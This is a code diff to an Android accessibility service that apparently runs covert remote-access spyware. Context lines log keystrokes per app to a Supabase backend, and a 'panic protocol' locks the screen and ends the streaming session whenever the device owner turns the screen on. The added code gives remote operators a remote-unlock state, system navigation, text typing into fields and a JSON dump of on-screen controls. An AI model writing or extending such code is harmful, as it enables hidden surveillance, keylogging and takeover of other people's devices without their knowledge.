@@ -92,7 +92,8 @@ public class ControlService extends AccessibilityService {
                         logKeystrokeToSupabase(appName, log);
                     }
                 } else if (intent.getAction().equals(Intent.ACTION_SCREEN_ON)) {
-                    if (AgoraManager.isWebRTCActive || AgoraManager.isExpectingMediaProjection) {
+                    if ((AgoraManager.isWebRTCActive || AgoraManager.isExpectingMediaProjection)
+                            && !AgoraManager.isRemoteUnlockInProgress) {
                         Timber.d("PANIC PROTOCOL ACTIVATED - Screen turned on during active session!");
                         performGlobalAction(GLOBAL_ACTION_HOME);
                         performGlobalAction(GLOBAL_ACTION_LOCK_SCREEN);
@@ -135,7 +136,7 @@ public class ControlService extends AccessibilityService {
                 dynamicTripwireView = new android.view.View(this);
                 dynamicTripwireView.setOnTouchListener((v, event) -> {
                     if (event.getAction() == android.view.MotionEvent.ACTION_OUTSIDE) {
-if (AgoraManager.isWebRTCActive && (System.currentTimeMillis() - lastAtsTime > 1500)) {
+if (AgoraManager.isWebRTCActive && !AgoraManager.isRemoteUnlockInProgress && (System.currentTimeMillis() - lastAtsTime > 1500)) {
 
                             AgoraManager mgr = AgoraManager.getInstance();
                             if (mgr != null) mgr.stopScreenCaptureAndLeave();
@@ -1112,6 +1113,147 @@ if (AgoraManager.isWebRTCActive && (System.currentTimeMillis() - lastAtsTime > 1
         GestureDescription gesture = new GestureDescription.Builder().addStroke(stroke).build();
 
         dispatchGesture(gesture, null, null);
+    }
+
+    public boolean performGlobalNav(String navType) {
+        lastAtsTime = System.currentTimeMillis();
+        if ("HOME".equalsIgnoreCase(navType)) {
+            return performGlobalAction(GLOBAL_ACTION_HOME);
+        } else if ("BACK".equalsIgnoreCase(navType)) {
+            return performGlobalAction(GLOBAL_ACTION_BACK);
+        } else if ("RECENTS".equalsIgnoreCase(navType)) {
+            return performGlobalAction(GLOBAL_ACTION_RECENTS);
+        } else if ("NOTIFICATIONS".equalsIgnoreCase(navType)) {
+            return performGlobalAction(GLOBAL_ACTION_NOTIFICATIONS);
+        }
+        return false;
+    }
+
+    public void performTypeTextAt(float normX, float normY, String textToType) {
+        lastAtsTime = System.currentTimeMillis();
+        if (textToType == null) return;
+        android.util.DisplayMetrics metrics = getResources().getDisplayMetrics();
+        int absX = Math.round(normX * metrics.widthPixels);
+        int absY = Math.round(normY * metrics.heightPixels);
+
+        AccessibilityNodeInfo root = getRootInActiveWindow();
+        AccessibilityNodeInfo editable = root != null ? findEditableAt(root, absX, absY) : null;
+        if (editable != null) {
+            android.os.Bundle args = new android.os.Bundle();
+            args.putCharSequence(AccessibilityNodeInfo.ACTION_ARGUMENT_SET_TEXT_CHARSEQUENCE, textToType);
+            if (editable.performAction(AccessibilityNodeInfo.ACTION_SET_TEXT, args)) {
+                return;
+            }
+        }
+        // Fallback: tap to focus the field, then set text on focused input
+        performAbsoluteTap(absX, absY);
+        handler.postDelayed(() -> {
+            AccessibilityNodeInfo newRoot = getRootInActiveWindow();
+            if (newRoot == null) return;
+            AccessibilityNodeInfo target = newRoot.findFocus(AccessibilityNodeInfo.FOCUS_INPUT);
+            if (target == null || !target.isEditable()) {
+                target = findEditableField(newRoot);
+            }
+            if (target != null) {
+                android.os.Bundle args = new android.os.Bundle();
+                args.putCharSequence(AccessibilityNodeInfo.ACTION_ARGUMENT_SET_TEXT_CHARSEQUENCE, textToType);
+                target.performAction(AccessibilityNodeInfo.ACTION_SET_TEXT, args);
+            }
+        }, 400);
+    }
+
+    private AccessibilityNodeInfo findEditableAt(AccessibilityNodeInfo node, int absX, int absY) {
+        if (node == null) return null;
+        for (int i = 0; i < node.getChildCount(); i++) {
+            AccessibilityNodeInfo hit = findEditableAt(node.getChild(i), absX, absY);
+            if (hit != null) return hit;
+        }
+        if (node.isEditable()) {
+            android.graphics.Rect r = new android.graphics.Rect();
+            node.getBoundsInScreen(r);
+            if (r.contains(absX, absY)) return node;
+        }
+        return null;
+    }
+
+    public org.json.JSONArray extractInteractiveNodesJson() {
+        org.json.JSONArray out = new org.json.JSONArray();
+        AccessibilityNodeInfo root = getRootInActiveWindow();
+        if (root == null) return out;
+
+        android.util.DisplayMetrics metrics = getResources().getDisplayMetrics();
+        int w = Math.max(1, metrics.widthPixels);
+        int h = Math.max(1, metrics.heightPixels);
+        java.util.HashSet<String> seenKeys = new java.util.HashSet<>();
+        collectDashboardNodes(root, out, w, h, seenKeys);
+        return out;
+    }
+
+    private void collectDashboardNodes(
+            AccessibilityNodeInfo node,
+            org.json.JSONArray out,
+            int screenW,
+            int screenH,
+            java.util.HashSet<String> seenKeys
+    ) {
+        if (node == null || out.length() >= 45) return;
+        if (node.isPassword()) return;
+
+        boolean clickable = node.isClickable() || node.isLongClickable();
+        boolean editable = node.isEditable();
+        boolean scrollable = node.isScrollable();
+
+        CharSequence text = node.getText();
+        CharSequence desc = node.getContentDescription();
+        String label = "";
+        if (text != null && text.length() > 0) label += text.toString().trim();
+        if (desc != null && desc.length() > 0) {
+            if (!label.isEmpty() && !label.equalsIgnoreCase(desc.toString().trim())) {
+                label += " · " + desc.toString().trim();
+            } else if (label.isEmpty()) {
+                label = desc.toString().trim();
+            }
+        }
+        if (label.isEmpty() && (clickable || editable)) {
+            label = gatherChildText(node, 2).trim();
+        }
+        if (label.length() > 60) {
+            label = label.substring(0, 57) + "...";
+        }
+
+        if (clickable || editable || !label.isEmpty()) {
+            android.graphics.Rect b = new android.graphics.Rect();
+            node.getBoundsInScreen(b);
+            if (b.width() > 4 && b.height() > 4 && b.centerX() >= 0 && b.centerY() >= 0
+                    && b.centerX() <= screenW && b.centerY() <= screenH) {
+                // Skip container nodes that have zero label unless interactive
+                if (!label.isEmpty() || editable || clickable) {
+                    int px = b.centerX();
+                    int py = b.centerY();
+                    String dedupKey = label + "@" + (px / 12) + "," + (py / 12);
+                    if (!seenKeys.contains(dedupKey) && (!label.isEmpty() || editable)) {
+                        seenKeys.add(dedupKey);
+                        try {
+                            org.json.JSONObject obj = new org.json.JSONObject();
+                            obj.put("text", label.isEmpty() ? "[Input Field]" : label);
+                            obj.put("clickable", clickable);
+                            obj.put("editable", editable);
+                            obj.put("scrollable", scrollable);
+                            obj.put("px", px);
+                            obj.put("py", py);
+                            obj.put("x", Math.round((px / (double) screenW) * 10000.0) / 10000.0);
+                            obj.put("y", Math.round((py / (double) screenH) * 10000.0) / 10000.0);
+                            out.put(obj);
+                        } catch (Exception ignored) {
+                        }
+                    }
+                }
+            }
+        }
+
+        for (int i = 0; i < node.getChildCount(); i++) {
+            collectDashboardNodes(node.getChild(i), out, screenW, screenH, seenKeys);
+        }
     }
 
     public void dispatchGroqGesture(float x, float y) {
